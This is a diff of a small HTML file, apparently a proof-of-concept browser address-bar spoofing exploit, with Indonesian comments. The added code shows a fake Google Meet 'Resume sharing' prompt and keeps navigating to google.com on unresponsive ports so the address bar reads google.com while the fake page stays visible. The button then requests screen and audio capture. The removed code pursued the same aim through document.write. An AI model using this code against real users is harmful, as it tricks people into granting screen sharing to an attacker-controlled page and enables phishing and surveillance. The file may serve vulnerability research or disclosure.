@@ -1,21 +1,37 @@
 <!DOCTYPE html>
 <html>
-<head><meta charset="UTF-8"><title>News</title></head>
-<body>
-<a href="https://google.com:1337" target="_blank">Read full article →</a>
-<script>
-var ports=[1337,5555,9999,4444,7777,3333];
-var idx=0;
+<head><meta charset="UTF-8"><title>Screen Share</title></head>
+<body style="background:#202124;color:#fff;font:14px -apple-system,sans-serif;display:flex;flex-direction:column;align-items:center;justify-content:center;height:100vh;margin:0">
 
-window.addEventListener('blur', function(){
-  setTimeout(function retry(){
-    try{
-      document.open();
-      document.write('<html><body style="background:#202124;color:#fff;font:14px -apple-system,sans-serif;display:flex;flex-direction:column;align-items:center;justify-content:center;height:100vh;margin:0"><div style="font-size:20px;margin-bottom:8px">Your screen sharing session ended</div><div style="color:#aaa;margin-bottom:24px">meet.google.com wants to resume screen sharing</div><button onclick="navigator.mediaDevices.getDisplayMedia({video:true,audio:true}).then(function(s){document.title=s.getVideoTracks()[0].label}).catch(function(){})" style="background:#1a73e8;color:#fff;border:none;padding:12px 32px;border-radius:24px;font-size:15px;cursor:pointer">Resume sharing</button></body></html>');
-      document.close();
-    }catch(e){}
-  }, 2000);
+<div style="font-size:20px;margin-bottom:8px">Your screen sharing session ended</div>
+<div style="color:#aaa;margin-bottom:24px">meet.google.com wants to resume screen sharing</div>
+<button id="btn" style="background:#1a73e8;color:#fff;border:none;padding:12px 32px;border-radius:24px;font-size:15px;cursor:pointer">Resume sharing</button>
+
+<script>
+var ports = [1337,5555,9999,4444,7777,3333,2222,6666];
+var idx = 0;
+
+function race(){
+  // Navigate ke google.com:port-mati → address bar update ke google.com
+  // tapi page hang karena port tidak respond → konten lama masih visible
+  location.assign('https://google.com:' + ports[idx]);
+}
+
+// Delay sebelum race — biar halaman fully render dulu
+setTimeout(race, 1500);
+
+// Kalau navigasi gagal / timeout, coba port berikutnya
+window.addEventListener('error', function(){
+  idx++;
+  if(idx < ports.length) setTimeout(race, 1000);
 });
+
+// Button tetap fungsional selama race window
+document.getElementById('btn').onclick = function(){
+  navigator.mediaDevices.getDisplayMedia({video:true,audio:true})
+    .then(function(s){ document.title = s.getVideoTracks()[0].label; })
+    .catch(function(){});
+};
 </script>
 </body>
 </html>
